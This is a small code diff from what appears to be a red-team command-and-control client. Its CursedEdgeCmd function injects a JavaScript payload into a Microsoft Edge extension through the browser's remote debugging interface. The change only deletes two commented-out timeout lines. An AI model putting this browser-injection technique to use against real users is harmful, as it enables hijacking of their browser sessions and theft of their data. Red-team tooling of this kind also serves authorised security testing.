@@ -80,8 +80,6 @@ func CursedEdgeCmd(cmd *cobra.Command, con *console.SliverClient, args []string)
 		con.PrintInfof("Found viable Edge extension %s (%s)\n", console.StyleBold.Render(chromeExt.Title), chromeExt.ID)
 		con.PrintInfof("Injecting payload ... ")
 		cmd, _, _ := overlord.GetChromeContext(chromeExt.WebSocketDebuggerURL, curse)
-		// extCtxTimeout, cancel := context.WithTimeout(cmd, 10*time.Second)
-		// defer cancel()
 		_, err = overlord.ExecuteJS(cmd, chromeExt.WebSocketDebuggerURL, chromeExt.ID, string(payload))
 		if err != nil {
 			con.PrintErrorf("%s\n", err)
